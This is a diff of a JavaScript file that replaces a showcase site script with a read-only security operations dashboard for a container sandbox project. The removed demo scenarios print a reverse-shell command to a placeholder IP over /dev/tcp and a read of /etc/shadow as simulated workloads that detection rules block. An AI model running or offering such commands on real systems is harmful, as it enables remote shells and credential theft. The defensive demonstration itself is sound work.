@@ -1,801 +1,929 @@
-/* Secure Container Sandbox — Showcase Website | Vanilla JavaScript */
-
 "use strict";
 
-/* Footer year */
-document.getElementById("year").textContent = new Date().getFullYear();
+/*
+ * Secure Container Sandbox — Security Operations Dashboard
+ *
+ * Reads live data from the read-only /api/* endpoints only. Mutating
+ * endpoints require a server-side admin token that is never embedded here.
+ * There is no polling and no automatic refresh: the page loads once and
+ * fetches fresh data only when the Refresh buttons are pressed.
+ */
 
-/* Navbar scroll state */
-const navbar = document.getElementById("navbar");
-window.addEventListener("scroll", () => {
-  navbar.classList.toggle("scrolled", window.scrollY > 20);
-});
+var API_BASE = (function () {
+    /* Same-origin API access is preferred: when the dashboard is served by
+       the backend itself (/dashboard), relative /api/* paths need no CORS.
+       Only when the site is statically previewed (e.g. /website/ on a dev
+       file server) do we address the local backend origin explicitly. The
+       preview port is never hardcoded; the backend's SCS_CORS_ORIGINS
+       allow-list decides which preview origins may call the API. */
+    try {
+        var loc = window.location;
+        if (loc && (loc.protocol === "http:" || loc.protocol === "https:") &&
+            loc.pathname.indexOf("/dashboard") === 0) {
+            return ""; /* backend-served dashboard: same origin as /api/* */
+        }
+    } catch (e) { /* non-browser context: keep the explicit default */ }
+    return "http://127.0.0.1:5000";
+})();
 
-/* Mobile menu */
-const hamburger = document.getElementById("hamburger");
-const navLinks = document.getElementById("nav-links");
+/* Shared data store — populated by async fetch calls. */
+var data = {};
 
-hamburger.addEventListener("click", () => {
-  const open = navLinks.classList.toggle("open");
-  hamburger.classList.toggle("open", open);
-  hamburger.setAttribute("aria-expanded", String(open));
-});
+/* ------------------------------------------------------------------ */
+/*  Small UI helpers                                                  */
+/* ------------------------------------------------------------------ */
 
-navLinks.querySelectorAll("a").forEach((link) => {
-  link.addEventListener("click", () => {
-    navLinks.classList.remove("open");
-    hamburger.classList.remove("open");
-    hamburger.setAttribute("aria-expanded", "false");
-  });
-});
-
-/* Scroll reveal */
-const revealObserver = new IntersectionObserver(
-  (entries) => {
-    entries.forEach((entry) => {
-      if (entry.isIntersecting) {
-        entry.target.classList.add("visible");
-        revealObserver.unobserve(entry.target);
-      }
-    });
-  },
-  { threshold: 0.12 }
-);
-document.querySelectorAll(".reveal").forEach((el) => revealObserver.observe(el));
-
-/* Hero stat counters */
-function countUp(el) {
-  const target = parseInt(el.dataset.count, 10);
-  const duration = 1200;
-  const start = performance.now();
-  function tick(now) {
-    const progress = Math.min((now - start) / duration, 1);
-    const eased = 1 - Math.pow(1 - progress, 3);
-    el.textContent = Math.round(target * eased) + (target === 100 ? "%" : "");
-    if (progress < 1) requestAnimationFrame(tick);
-  }
-  requestAnimationFrame(tick);
+function pill(label, state) {
+    /* Returns an HTML string for a status pill. state: "on" | "off" | "warn" | "neutral" */
+    return '<span class="pill ' + state + '">' + label + "</span>";
 }
 
-const statObserver = new IntersectionObserver(
-  (entries) => {
-    entries.forEach((entry) => {
-      if (entry.isIntersecting) {
-        countUp(entry.target);
-        statObserver.unobserve(entry.target);
-      }
+function makeRow(label, contentHTML) {
+    var row = document.createElement("div");
+    row.className = "status-row";
+    row.innerHTML = "<strong>" + label + "</strong>" + contentHTML;
+    return row;
+}
+
+function esc(text) {
+    return String(text == null ? "" : text)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;")
+        .replace(/'/g, "&#39;");
+}
+
+function setText(id, value) {
+    var el = document.getElementById(id);
+    if (el) { el.textContent = value; }
+}
+
+function setHTML(id, html) {
+    var el = document.getElementById(id);
+    if (el) { el.innerHTML = html; }
+}
+
+function setConnection(online) {
+    var dot = document.getElementById("conn-dot");
+    var txt = document.getElementById("conn-text");
+    if (dot) { dot.className = "conn-dot " + (online ? "on" : "off"); }
+    if (txt) { txt.textContent = online ? "Backend Connected" : "Backend Unavailable"; }
+}
+
+function showHint(msg) {
+    var hint = document.getElementById("status-hint");
+    if (hint) { hint.textContent = msg; }
+}
+
+function severityState(sev) {
+    var s = String(sev || "").toUpperCase();
+    if (s === "CRITICAL") { return "off"; }
+    if (s === "HIGH") { return "warn"; }
+    if (s === "MEDIUM") { return "neutral"; }
+    return "on";
+}
+
+function formatTime(ts) {
+    if (!ts) { return "unknown"; }
+    var d = new Date(ts);
+    if (isNaN(d.getTime())) { return String(ts); }
+    return d.toISOString().replace("T", " ").replace("Z", "");
+}
+
+/* ------------------------------------------------------------------ */
+/*  Fetch helpers                                                     */
+/* ------------------------------------------------------------------ */
+
+function toJSON(resp) {
+    /* Always parse JSON — some endpoints return informative bodies
+       even on non-200 statuses (e.g. /api/sandbox returns 503 with a
+       JSON body describing the cluster state). */
+    return resp.json().catch(function () { return {}; });
+}
+
+/* /api/config with the canonical failure-capture pattern. */
+function fetchConfig() {
+    return fetch(API_BASE + "/api/config")
+        .then(toJSON)
+        .then(function (json) { data.config = json; })
+        .catch((e) => { data.config = { error: e.message }; });
+}
+
+/* Generic fetch for every other read-only endpoint. */
+function fetchEndpoint(path, key) {
+    return fetch(API_BASE + path)
+        .then(toJSON)
+        .then(function (json) { data[key] = json; })
+        .catch(function (e) { data[key] = { error: e.message || String(e) }; });
+}
+
+
+/* ------------------------------------------------------------------ */
+/*  Offline fallback rendering (backend unreachable)                  */
+/* ------------------------------------------------------------------ */
+
+function renderOffline() {
+    setConnection(false);
+    showHint("Backend unavailable — data cannot be loaded. Click Refresh to retry.");
+
+    /* Status grid — exactly 6 rows. */
+    var grid = document.getElementById("status-grid");
+    if (grid) {
+        grid.innerHTML = "";
+        grid.appendChild(makeRow("API Backend", pill("Offline", "off")));
+        grid.appendChild(makeRow("Modules", pill("Unavailable", "off")));
+        grid.appendChild(makeRow("Sandbox", pill("Unavailable", "off")));
+        grid.appendChild(makeRow("Detections", pill("No Events", "off")));
+        grid.appendChild(makeRow("Incidents", pill("No Incidents", "off")));
+        grid.appendChild(makeRow("Cloud (AWS)", pill("Unavailable", "off")));
+    }
+
+    /* Module registry — all 7 modules shown as Unavailable. */
+    var mods = document.querySelectorAll(".module-status");
+    mods.forEach(function (el) {
+        el.innerHTML = '<span class="module-meta">' + pill("Unavailable", "off") + "</span>";
     });
-  },
-  { threshold: 0.6 }
-);
-document.querySelectorAll(".stat-num").forEach((el) => statObserver.observe(el));
+    [1, 2, 3, 4, 5, 6, 7].forEach(function (n) {
+        setHTML("module-" + n + "-live", "Unavailable — backend offline.");
+    });
 
-/* Demo: simulated detection -> response pipeline.
-   Front-end simulation only. Module 5 response is depicted as deterministic,
-   rule-based enforcement. Module 7 AI is advisory-only and never enforces. */
-const demoConsole = document.getElementById("demo-console");
-const demoVerdict = document.getElementById("demo-verdict");
+    /* Live test detail card (vulnerability report only). */
+    setHTML("live-scan", pill("Unavailable", "off") + '<div class="aws-detail">No scan data.</div>');
 
-const SCENARIOS = {
-  "reverse-shell": {
-    label: "Reverse Shell Attempt",
-    steps: [
-      { type: "info", text: "[workload] sh -c 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'" },
-      { type: "detect", text: "[falco] WARNING Suspicious outbound shell detected (container=sandbox-demo, user=root)" },
-      { type: "info", text: "[pipeline] Event captured and correlated -> workload=sandbox-demo" },
-      { type: "info", text: "[pipeline] Evaluating deterministic response rules (rule-set v1) ..." },
-      { type: "response", text: "[response] MATCH: rule 'deny-reverse-shell' -> ENFORCE: terminate workload" },
-      { type: "response", text: "[response] Workload 'sandbox-demo' terminated - threat contained" },
-      { type: "ok", text: "[archival] Event + response action archived to AWS / logged to CloudWatch" },
-      { type: "ok", text: "[ai-advisory] AI generates advisory summary for analyst review (advisory only - no enforcement)" }
-    ],
-    verdict: { text: "RESULT: Threat contained - deterministic rule 'deny-reverse-shell' enforced.", cls: "verdict-blocked" }
-  },
-  "sensitive-read": {
-    label: "Sensitive File Read",
-    steps: [
-      { type: "info", text: "[workload] cat /etc/shadow" },
-      { type: "detect", text: "[falco] WARNING Read of sensitive file outside allowed set (container=sandbox-demo)" },
-      { type: "info", text: "[pipeline] Event captured and correlated -> workload=sandbox-demo" },
-      { type: "info", text: "[pipeline] Evaluating deterministic response rules (rule-set v1) ..." },
-      { type: "response", text: "[response] MATCH: rule 'deny-sensitive-read' -> ENFORCE: kill offending process + alert" },
-      { type: "response", text: "[response] Offending process terminated - workload retained under watch" },
-      { type: "ok", text: "[archival] Event + response action archived to AWS / logged to CloudWatch" },
-      { type: "ok", text: "[ai-advisory] AI provides advisory context for analyst investigation (advisory only - no enforcement)" }
-    ],
-    verdict: { text: "RESULT: Rule 'deny-sensitive-read' enforced - offending process terminated.", cls: "verdict-blocked" }
-  },
-  "normal": {
-    label: "Normal Workload",
-    steps: [
-      { type: "info", text: "[workload] python3 app.py --serve --port 8080" },
-      { type: "info", text: "[falco] Runtime activity within expected behavioural baseline" },
-      { type: "info", text: "[pipeline] No rule matches - no response action required" },
-      { type: "ok", text: "[archival] Routine events logged to CloudWatch (observability layer)" },
-      { type: "ok", text: "[ai-advisory] AI may offer advisory observations for review (advisory only - no enforcement)" }
-    ],
-    verdict: { text: "RESULT: No threats detected - workload continues running normally.", cls: "verdict-safe" }
-  }
+    /* Detections (Module 4). */
+    setHTML("detection-state", '<span class="state-banner unavailable">Unavailable &mdash; waiting for backend.</span>');
+    setHTML("detection-list", "");
+    var detEmpty = document.getElementById("detection-empty");
+    if (detEmpty) { detEmpty.style.display = "none"; }
+
+    /* Incidents (Module 5). */
+    setHTML("incident-state", '<span class="state-banner unavailable">Unavailable &mdash; waiting for backend.</span>');
+    setHTML("incident-list", "");
+    var incEmpty = document.getElementById("incident-empty");
+    if (incEmpty) { incEmpty.style.display = "none"; }
+
+    /* Cloud Integration (Module 6). */
+    setHTML("aws-live-status",
+        pill("Unavailable", "off") +
+        '<div class="aws-detail">Configuration cannot be loaded.</div>');
+
+    /* AI (Module 7). */
+    setHTML("ai-analysis", '<span class="state-banner unavailable">Unavailable &mdash; waiting for backend.</span>');
+    setHTML("ai-reports", "");
+
+    /* KPI cards. */
+    setText("kpi-modules-value", "—");
+    setText("kpi-vulns-value", "—");
+    setText("kpi-detections-value", "—");
+    setText("kpi-incidents-value", "—");
+    setText("kpi-cloud-value", "—");
+}
+/* ------------------------------------------------------------------ */
+/*  Online rendering                                                   */
+/* ------------------------------------------------------------------ */
+
+function badge(label, cls, count) {
+    return '<span class="report-badge ' + cls + '">' + label + ": " + count + "</span>";
+}
+
+/* ---- Module cards ------------------------------------------------- */
+function renderModules() {
+    var mods = document.querySelectorAll(".module-status");
+    var list = (data.modules && !data.modules.error && Array.isArray(data.modules.modules))
+        ? data.modules.modules : [];
+
+    if (list.length === 0) {
+        mods.forEach(function (el) {
+            el.innerHTML = '<span class="module-meta">' + pill("Unavailable", "off") + "</span>";
+        });
+        return;
+    }
+
+    var map = {};
+    list.forEach(function (m) { map[m.id] = m; });
+
+    mods.forEach(function (el, i) {
+        var modId = i + 1;
+        var m = map[modId];
+        if (!m) {
+            el.innerHTML = '<span class="module-meta">' + pill("Not Present", "off") + "</span>";
+            return;
+        }
+        var state = m.status === "implemented" ? "on" : "off";
+        el.innerHTML = '<span class="module-meta">' + pill(String(m.status || "unknown"), state) + "</span>";
+    });
+
+    var live = {
+        1: moduleLive1(),
+        2: moduleLive2(),
+        3: moduleLive3(),
+        4: moduleLive4(),
+        5: moduleLive5(),
+        6: moduleLive6(),
+        7: moduleLive7()
+    };
+    Object.keys(live).forEach(function (key) {
+        setHTML("module-" + key + "-live", live[key]);
+    });
+}
+
+function moduleLive1() {
+    var rep = data.scanReport;
+    var img = (rep && rep.report && rep.report.ArtifactName) || "secure-container-sandbox:v1";
+    return "Built image: <code>" + esc(img) + "</code> · hardened, non-root.";
+}
+
+function moduleLive2() {
+    var scan = data.scanReport;
+    if (!scan || scan.error || !scan.available) {
+        return pill("No report", "off") + ' <span class="live-muted">No scan report available.</span>';
+    }
+    var sums = vulnSummary(scan.report || scan);
+    if (sums.total === 0) {
+        return pill("Clean", "on") + ' <span class="live-muted">No vulnerabilities found.</span>';
+    }
+    return badge("CRITICAL", "critical", sums.CRITICAL) + " " +
+        badge("HIGH", "high", sums.HIGH) + " " +
+        badge("MEDIUM", "medium", sums.MEDIUM) + " " +
+        badge("LOW", "low", sums.LOW);
+}
+
+function moduleLive3() {
+    var sb = data.sandbox;
+    if (!sb || sb.error || !sb.available) {
+        return pill("Unavailable", "off") + ' <span class="live-muted">Cluster not reachable.</span>';
+    }
+    return pill("Live", "on") + ' <span class="live-muted">' +
+        esc(String(sb.replicas ? (sb.replicas.ready + "/" + (sb.replicas.desired || 0)) : "N/A")) +
+        " replicas ready.</span>";
+}
+
+function moduleLive4() {
+    var det = data.detections;
+    if (!det || det.error || !det.available) {
+        return pill("No Log", "off") + ' <span class="live-muted">Falco alert log absent.</span>';
+    }
+    if (det.count === 0) {
+        return pill("Clear", "on") + ' <span class="live-muted">No detection events.</span>';
+    }
+    return pill(det.count + " event(s)", "warn") + ' <span class="live-muted">Recent alerts.</span>';
+}
+
+function moduleLive5() {
+    var inc = data.incidents;
+    if (!inc || inc.error || !inc.available) {
+        return pill("No Log", "off") + ' <span class="live-muted">Incident audit log absent.</span>';
+    }
+    if (inc.count === 0) {
+        return pill("Clear", "on") + ' <span class="live-muted">No incidents recorded.</span>';
+    }
+    return pill(inc.count + " incident(s)", "warn") + ' <span class="live-muted">Audit records.</span>';
+}
+
+function moduleLive6() {
+    var aws = data.awsStatus;
+    if (!aws || aws.error) {
+        return pill("Unavailable", "off");
+    }
+    return aws.configured
+        ? pill("Configured", "on") + ' <span class="live-muted">AWS archival ready.</span>'
+        : pill("Not Configured", "off") + ' <span class="live-muted">No AWS variables set.</span>';
+}
+
+function moduleLive7() {
+    var ai = data.aiAnalysis;
+    var reports = (data.aiReports && data.aiReports.reports) || [];
+    var count = (ai && !ai.error && ai.records) ? ai.records.length : 0;
+    var repN = (reports && reports.length) ? reports.length : 0;
+    return ' <span class="live-muted">Advisory-only.</span> ' +
+        pill("Records " + count, count > 0 ? "warn" : "neutral") + " " +
+        pill("Reports " + repN, repN > 0 ? "warn" : "neutral");
+}
+
+function vulnSummary(report) {
+    var sums = { CRITICAL: 0, HIGH: 0, MEDIUM: 0, LOW: 0, total: 0 };
+    var results = (report && (report.Results || report.results)) || [];
+    if (!Array.isArray(results)) { return sums; }
+    results.forEach(function (r) {
+        (r.Vulnerabilities || r.vulnerabilities || []).forEach(function (v) {
+            var s = String(v.Severity || v.severity || "LOW").toUpperCase();
+            if (sums.hasOwnProperty(s)) { sums[s]++; }
+            sums.total++;
+        });
+    });
+    return sums;
+}
+/* ---- Sandbox (Module 3) ------------------------------------------- */
+function renderSandbox() {
+    var sb = data.sandbox;
+    var live = document.getElementById("module-3-live");
+    if (!live) { return; }
+
+    if (!sb || sb.error || !sb.available) {
+        return; /* moduleLive3() fallback already reflects unavailability as a pill */
+    }
+
+    var html = "";
+    if (sb.namespace) { html += '<span class="sbox-item"><span class="sbox-label">Namespace</span><code>' + esc(sb.namespace) + "</code></span>"; }
+    if (sb.deployment) { html += '<span class="sbox-item"><span class="sbox-label">Deployment</span><code>' + esc(sb.deployment) + "</code></span>"; }
+
+    var pods = sb.pods;
+    if (pods && pods.total !== undefined) {
+        html += '<span class="sbox-item"><span class="sbox-label">Pods</span>' + esc(pods.running) + " / " + esc(pods.total) + " running</span>";
+    }
+    if (sb.app_health) { html += '<span class="sbox-item"><span class="sbox-label">App /health</span>' + esc(String(sb.app_health.status)) + "</span>"; }
+
+    var controls = "";
+    var che = sb.security_controls;
+    if (che) {
+        var items = "";
+        Object.keys(che).forEach(function (k) {
+            var ok = !!che[k];
+            items += '<span class="control-item ' + (ok ? "pass" : "fail") + '">' + k + ": " + (ok ? "enforced" : "not set") + "</span>";
+        });
+        controls = '<div class="control-list">' + items + "</div>";
+    }
+
+    live.innerHTML = pill("Cluster Reachable", "on") + '<div class="sbox-grid">' + html + "</div>" + controls;
+}
+
+/* ---- Detections (Module 4) ---------------------------------------- */
+function renderDetections() {
+    var stateEl = document.getElementById("detection-state");
+    var listEl = document.getElementById("detection-list");
+    var emptyEl = document.getElementById("detection-empty");
+    var liveEl = document.getElementById("live-detect");
+    var det = data.detections;
+
+    if (!stateEl || !listEl || !emptyEl) { return; }
+
+    if (!det || det.error) {
+        stateEl.innerHTML = '<span class="state-banner unavailable">Unavailable &mdash; ' +
+            esc(det && det.error ? det.error : "waiting for backend.") + "</span>";
+        listEl.innerHTML = "";
+        emptyEl.style.display = "none";
+        if (liveEl) { liveEl.innerHTML = pill("Unavailable", "off"); }
+        return;
+    }
+
+    if (!det.available) {
+        stateEl.innerHTML = '<span class="state-banner unavailable">Unavailable &mdash; no Falco alert log present.</span>';
+        listEl.innerHTML = "";
+        emptyEl.style.display = "none";
+        if (liveEl) { liveEl.innerHTML = pill("No Log", "off") + '<div class="aws-detail">Alert log file not found on the backend.</div>'; }
+        return;
+    }
+
+    if (det.count === 0 || !det.records || det.records.length === 0) {
+        stateEl.innerHTML = '<span class="state-banner available">No detection events available.</span>';
+        listEl.innerHTML = "";
+        emptyEl.style.display = "block";
+        if (liveEl) { liveEl.innerHTML = pill("Clear", "on") + '<div class="aws-detail">No detection events in the alert log.</div>'; }
+        return;
+    }
+
+    stateEl.innerHTML = '<span class="state-banner available">' + det.count + " event(s) loaded.</span>";
+    emptyEl.style.display = "none";
+    listEl.innerHTML = "";
+    det.records.forEach(function (ev) {
+        var li = document.createElement("li");
+        li.className = "detection-item";
+        var sev = ev.severity || ev.priority || "unknown";
+        var time = ev.timestamp || ev.time || ev.created_at || "unknown";
+        var rule = ev.rule || ev.rule_name || ev.output || "unknown";
+        li.innerHTML =
+            '<div class="item-header"><span class="item-rule">' + esc(rule) + "</span>" +
+            pill(String(sev).toUpperCase(), severityState(sev)) + "</div>" +
+            '<div class="item-meta"><span class="item-field"><span class="field-label">Time:</span> ' + esc(time) +
+            '</span><span class="item-field"><span class="field-label">Source:</span> Falco</span></div>';
+        listEl.appendChild(li);
+    });
+    if (liveEl) { liveEl.innerHTML = pill(det.count + " event(s)", "warn"); }
+}
+/* ---- Incidents (Module 5) ----------------------------------------- */
+function renderIncidents() {
+    var stateEl = document.getElementById("incident-state");
+    var listEl = document.getElementById("incident-list");
+    var emptyEl = document.getElementById("incident-empty");
+    var liveEl = document.getElementById("live-incident");
+    var inc = data.incidents;
+
+    if (!stateEl || !listEl || !emptyEl) { return; }
+
+    if (!inc || inc.error) {
+        stateEl.innerHTML = '<span class="state-banner unavailable">Unavailable &mdash; ' +
+            esc(inc && inc.error ? inc.error : "waiting for backend.") + "</span>";
+        listEl.innerHTML = "";
+        emptyEl.style.display = "none";
+        if (liveEl) { liveEl.innerHTML = pill("Unavailable", "off"); }
+        return;
+    }
+
+    if (!inc.available) {
+        stateEl.innerHTML = '<span class="state-banner unavailable">Unavailable &mdash; no incident audit log present.</span>';
+        listEl.innerHTML = "";
+        emptyEl.style.display = "none";
+        if (liveEl) { liveEl.innerHTML = pill("No Log", "off") + '<div class="aws-detail">Incident audit log file not found on the backend.</div>'; }
+        return;
+    }
+
+    if (inc.count === 0 || !inc.records || inc.records.length === 0) {
+        stateEl.innerHTML = '<span class="state-banner available">No incidents recorded.</span>';
+        listEl.innerHTML = "";
+        emptyEl.style.display = "block";
+        if (liveEl) { liveEl.innerHTML = pill("Clear", "on") + '<div class="aws-detail">No incidents in the audit log.</div>'; }
+        return;
+    }
+
+    stateEl.innerHTML = '<span class="state-banner available">' + inc.count + " incident(s) loaded.</span>";
+    emptyEl.style.display = "none";
+    listEl.innerHTML = "";
+    inc.records.forEach(function (item) {
+        var li = document.createElement("li");
+        li.className = "incident-item";
+        var title = item.event_rule || item.rule || item.event ||
+                    item.id || item.incident_id || item.name || "incident";
+        var sev = item.severity || "";
+        var status = String(item.status || item.result || item.response_action || "");
+        var pillLabel = sev ? String(sev).toUpperCase() : (status || "open");
+        var time = formatTime(item.time || item.timestamp || item.created_at || "");
+        var metaLine = "Module 5" + (status ? " · " + status : "");
+
+        /* Response flow is derived ONLY from the real "steps" array recorded
+           by Module 5. Records without steps simply show no flow line. */
+        var steps = Array.isArray(item.steps) ? item.steps : [];
+        var flowHTML = "";
+        if (steps.length) {
+            flowHTML = '<div class="incident-flow"><span class="flow-label">Response:</span>' +
+                steps.map(function (s) {
+                    return '<span class="flow-step">' + esc((s && s.step) ? s.step : s) + "</span>";
+                }).join('<span class="flow-arrow" aria-hidden="true">→</span>') +
+                "</div>";
+        }
+
+        li.innerHTML =
+            '<div class="item-header"><span class="item-rule incident-title">' + esc(title) + "</span>" +
+            pill(pillLabel, sev ? severityState(sev) : severityState(status)) + "</div>" +
+            '<div class="item-meta incident-meta"><span>' + esc(metaLine) +
+            '</span><span class="incident-time">' + esc(time) + "</span></div>" + flowHTML;
+        listEl.appendChild(li);
+    });
+    if (liveEl) { liveEl.innerHTML = pill(inc.count + " incident(s)", "warn"); }
+}
+
+/* ---- Vulnerability scan (Module 2) --------------------------------- */
+function renderSecurity() {
+    var el = document.getElementById("live-scan");
+    if (!el) { return; }
+    var scan = data.scanReport;
+
+    if (!scan || scan.error) {
+        el.innerHTML = pill("Unavailable", "off") +
+            '<div class="aws-detail">' + esc(scan && scan.error ? scan.error : "no scan report available.") + "</div>";
+        return;
+    }
+    if (!scan.available) {
+        el.innerHTML = pill("No Report", "off") +
+            '<div class="aws-detail">' + esc(scan.error || "No vulnerability report exists yet.") + "</div>";
+        return;
+    }
+
+    var report = scan.report || scan;
+    var sums = vulnSummary(report);
+    var created = report.CreatedAt || scan.scanned_at || scan.timestamp || "unknown";
+    var image = report.ArtifactName || "unknown";
+
+    var html = '<div class="report-summary">' + badge("CRITICAL", "critical", sums.CRITICAL) +
+        badge("HIGH", "high", sums.HIGH) +
+        badge("MEDIUM", "medium", sums.MEDIUM) +
+        badge("LOW", "low", sums.LOW) + "</div>";
+    html += '<div class="aws-detail">Image: <code>' + esc(image) + "</code> · Scan: " + esc(created) + "</div>";
+
+    var rows = "";
+    (report.Results || []).forEach(function (r) {
+        (r.Vulnerabilities || []).slice(0, 25).forEach(function (v) {
+            rows += "<tr><td>" + esc(v.VulnerabilityID || "") +
+                "</td><td>" + esc(v.Severity || "") +
+                "</td><td>" + esc(v.PkgName || "") +
+                "</td><td>" + esc(v.InstalledVersion || "") +
+                "</td><td>" + esc(v.FixedVersion || "") + "</td></tr>";
+        });
+    });
+    if (rows) {
+        html += '<table class="vuln-table"><thead><tr><th>Vulnerability</th><th>Severity</th><th>Package</th><th>Installed</th><th>Fixed In</th></tr></thead><tbody>' + rows + "</tbody></table>";
+    }
+    el.innerHTML = html;
+}
+/* ---- AI (Module 7) ------------------------------------------------- */
+function renderAI() {
+    var stateEl = document.getElementById("ai-analysis");
+    var stockEl = document.getElementById("ai-reports");
+    var liveEl = document.getElementById("live-ai");
+    var ai = data.aiAnalysis;
+    var reports = (data.aiReports && !data.aiReports.error && data.aiReports.reports) || [];
+
+    if (!stateEl) { return; }
+
+    if (!ai || ai.error) {
+        stateEl.innerHTML = '<span class="state-banner unavailable">Unavailable &mdash; ' +
+            esc(ai && ai.error ? ai.error : "AI module not reachable.") + "</span>";
+        if (liveEl) { liveEl.innerHTML = pill("Unavailable", "off"); }
+        return;
+    }
+
+    var records = (ai.records && ai.records.length) ? ai.records.length : 0;
+    var repN = (reports && reports.length) ? reports.length : 0;
+
+    if (records === 0 && repN === 0) {
+        stateEl.innerHTML = '<span class="state-banner available">AI module available &mdash; no advisory records or reports yet.</span>';
+        if (stockEl) { stockEl.innerHTML = ""; }
+        if (liveEl) { liveEl.innerHTML = pill("0 Records", "neutral") + " " + pill("0 Reports", "neutral"); }
+        return;
+    }
+
+    var html = '<div class="report-summary">' +
+        '<span class="report-badge low">Advisories: ' + records + "</span>" +
+        '<span class="report-badge low">Report files: ' + repN + "</span></div>";
+    if (records > 0) {
+        (ai.records || []).slice(0, 10).forEach(function (a) {
+            var recs = (a.defensive_recommendations || []);
+            var steps = (a.investigation_steps || []);
+            /* Compact expand/collapse card: native <details>/<summary> gives
+               an accessible toggle with no extra JavaScript or animation.
+               All expanded content comes from the real analysis record. */
+            html += '<details class="ai-card">' +
+                '<summary class="ai-card-summary">' +
+                    '<span class="ai-card-top">' +
+                        '<span class="ai-event">' + esc(a.event_rule || a.analysis_id || "analysis record") + "</span>" +
+                        '<span class="report-badge ' + esc(String(a.severity || "LOW").toLowerCase()) + '">' + esc(a.severity || "LOW") + "</span>" +
+                        (a.degraded ? '<span class="report-badge high">rule-based</span>' : "") +
+                    "</span>" +
+                    '<span class="ai-card-meta"><span>' + esc("Module 7 · " + (a.model || "unknown model")) + '</span><span class="ai-time">' + esc(formatTime(a.created)) + "</span></span>" +
+                    (a.summary ? '<span class="ai-summary">' + esc(a.summary) + "</span>" : "") +
+                    '<span class="ai-expand" aria-hidden="true"></span>' +
+                "</summary>" +
+                '<div class="ai-card-body">' +
+                    (a.why_suspicious ? '<div class="ai-block"><span class="ai-block-title">Why suspicious</span>' + esc(a.why_suspicious) + "</div>" : "") +
+                    (a.likely_impact ? '<div class="ai-block"><span class="ai-block-title">Likely impact</span>' + esc(a.likely_impact) + "</div>" : "") +
+                    (recs.length ? '<div class="ai-block"><span class="ai-block-title">Defensive recommendations</span><ul>' +
+                        recs.map(function (r) { return "<li>" + esc(r) + "</li>"; }).join("") + "</ul></div>" : "") +
+                    (steps.length ? '<div class="ai-block"><span class="ai-block-title">Investigation steps</span><ul>' +
+                        steps.map(function (s) { return "<li>" + esc(s) + "</li>"; }).join("") + "</ul></div>" : "") +
+                    (a.deterministic_response ? '<div class="ai-response"><span class="ai-block-title">Deterministic response (Module 5)</span>' + esc(a.deterministic_response) + "</div>" : "") +
+                    '<div class="ai-block"><span class="ai-block-title">Analyzed at</span>' + esc(a.created || "") + "</div>" +
+                "</div>" +
+            "</details>";
+        });
+    }
+    stateEl.innerHTML = html;
+    if (stockEl) {
+        stockEl.innerHTML = repN > 0
+            ? "<h4>Available report files</h4><ul class=\"report-list\">" +
+              reports.map(function (r) { return "<li>" + esc(r.name) + (r.size ? " (" + esc(r.size) + " bytes)" : "") + "</li>"; }).join("") +
+              "</ul>"
+            : "";
+    }
+    if (liveEl) { liveEl.innerHTML = pill("Advisory-only", "neutral") + " " + pill(records + " records", "neutral"); }
+}
+
+/* ---- AWS (Module 6) ------------------------------------------------ */
+function renderAWS() {
+    var el = document.getElementById("aws-live-status");
+    var liveEl = document.getElementById("live-cloud");
+    var kpiEl = document.getElementById("kpi-cloud-value");
+    var aws = data.awsStatus;
+
+    if (!el) { return; }
+
+    if (!aws || aws.error) {
+        el.innerHTML = pill("Unavailable", "off") + '<div class="aws-detail">AWS status cannot be loaded.</div>';
+        if (liveEl) { liveEl.innerHTML = pill("Unavailable", "off"); }
+        return;
+    }
+
+    if (!aws.configured) {
+        el.innerHTML = pill("Not Configured", "off") +
+            '<div class="aws-detail">AWS environment variables are not set on the backend. Module 6 archival is unavailable.</div>';
+        if (liveEl) { liveEl.innerHTML = pill("Not Configured", "off"); }
+        if (kpiEl) { kpiEl.textContent = "Not configured"; }
+        return;
+    }
+
+    var varsHtml = "";
+    var vs = aws.variables_set || {};
+    Object.keys(vs).forEach(function (name) {
+        varsHtml += '<span class="aws-var ' + (vs[name] ? "set" : "") + '">' + esc(name) + (vs[name] ? " set" : " unset") + "</span>";
+    });
+
+    el.innerHTML =
+        '<div class="aws-head">' + pill("Configured", "on") + "</div>" +
+        '<div class="aws-detail">CLI installed: ' + (aws.cli_installed ? "yes" : "no") +
+        " · Default log group: <code>" + esc(aws.log_group_default || "—") + "</code></div>" +
+        '<div class="aws-vars">' + varsHtml + "</div>" +
+        '<div class="aws-detail">Archival sync runs only on the server via the authenticated admin path;the browser never performs AWS operations.</div>';
+
+    if (liveEl) { liveEl.innerHTML = pill("Configured", "on") + '<div class="aws-detail">AWS archival + CloudWatch mirror ready.</div>'; }
+    if (kpiEl) { kpiEl.textContent = "Configured"; }
+}
+/* ---- KPI + status grid + top-level orchestration ------------------- */
+function renderKPIs() {
+    var mods = (data.modules && !data.modules.error && Array.isArray(data.modules.modules)) ? data.modules.modules : [];
+    var impl = mods.filter(function (m) { return m.status === "implemented"; }).length;
+    setText("kpi-modules-value", data.modules && !data.modules.error ? (impl + "/7") : "—");
+
+    var scan = data.scanReport;
+    if (scan && !scan.error && scan.available) {
+        var sums = vulnSummary(scan.report || scan);
+        setText("kpi-vulns-value", sums.total > 0 ? String(sums.total) + " (" + sums.CRITICAL + " crit)" : "0");
+    } else {
+        setText("kpi-vulns-value", "—");
+    }
+
+    var det = data.detections;
+    setText("kpi-detections-value", det && !det.error && det.available ? String(det.count) : "—");
+    var inc = data.incidents;
+    setText("kpi-incidents-value", inc && !inc.error && inc.available ? String(inc.count) : "—");
+}
+
+function renderStatusGrid(online) {
+    var grid = document.getElementById("status-grid");
+    if (!grid) { return; }
+    grid.innerHTML = "";
+
+    if (!online) {
+        renderOffline();
+        return;
+    }
+
+    var healthOk = data.health && !data.health.error;
+    grid.appendChild(makeRow("API Backend", healthOk ? pill("Connected", "on") : pill("Error", "off")));
+
+    var mods = (data.modules && !data.modules.error && Array.isArray(data.modules.modules)) ? data.modules.modules : [];
+    var total = mods.length;
+    var implemented = mods.filter(function (m) { return m.status === "implemented"; }).length;
+    grid.appendChild(makeRow("Modules", total ? pill(implemented + "/" + total + " implemented", implemented === total ? "on" : "warn") : pill("Unavailable", "off")));
+
+    var scan = data.scanReport;
+    grid.appendChild(makeRow("Vulnerability Report", scan && !scan.error && scan.available ? pill("Available", "on") : pill("No report", "off")));
+
+    var sb = data.sandbox;
